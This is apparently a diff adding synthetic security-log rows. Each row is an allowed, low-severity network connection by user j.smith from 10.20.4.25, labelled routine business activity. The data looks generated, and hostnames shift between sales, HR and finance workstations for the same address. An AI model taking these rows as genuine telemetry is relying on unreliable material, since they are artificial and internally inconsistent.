+2026-11-18T15:12:00,stream:network_traffic,network,ws-sales-021,j.smith,10.20.4.25,10.20.1.11,allowed,,,,,,,69358,informational,low,Finance,,Routine business network activity
+2026-11-18T15:15:00,stream:network_traffic,network,ws-fin-014,j.smith,10.20.4.25,1.1.1.1,allowed,,,,,,,83361,informational,low,Finance,,Routine business network activity
+2026-11-18T15:18:00,stream:network_traffic,network,ws-fin-014,j.smith,10.20.4.25,10.20.1.11,allowed,,,,,,,104752,informational,low,Finance,,Routine business network activity
+2026-11-18T15:21:00,stream:network_traffic,network,ws-fin-014,j.smith,10.20.4.25,1.1.1.1,allowed,,,,,,,79642,informational,low,Finance,,Routine business network activity
+2026-11-18T15:24:00,stream:network_traffic,network,ws-hr-006,j.smith,10.20.4.25,10.20.1.11,allowed,,,,,,,20016,informational,low,Finance,,Routine business network activity
+2026-11-18T15:27:00,stream:network_traffic,network,ws-fin-014,j.smith,10.20.4.25,10.20.1.11,allowed,,,,,,,148585,informational,low,Finance,,Routine business network activity
+2026-11-18T15:30:00,stream:network_traffic,network,ws-fin-014,j.smith,10.20.4.25,10.20.1.10,allowed,,,,,,,141937,informational,low,Finance,,Routine business network activity
+2026-11-18T15:33:00,stream:network_traffic,network,ws-fin-014,j.smith,10.20.4.25,1.1.1.1,allowed,,,,,,,70520,informational,low,Finance,,Routine business network activity
+2026-11-18T15:36:00,stream:network_traffic,network,ws-fin-014,j.smith,10.20.4.25,10.20.1.11,allowed,,,,,,,19033,informational,low,Finance,,Routine business network activity
+2026-11-18T15:39:00,stream:network_traffic,network,ws-fin-014,j.smith,10.20.4.25,10.20.1.11,allowed,,,,,,,75707,informational,low,Finance,,Routine business network activity
+2026-11-18T15:42:00,stream:network_traffic,network,ws-fin-014,j.smith,10.20.4.25,10.20.1.11,allowed,,,,,,,143401,informational,low,Finance,,Routine business network activity
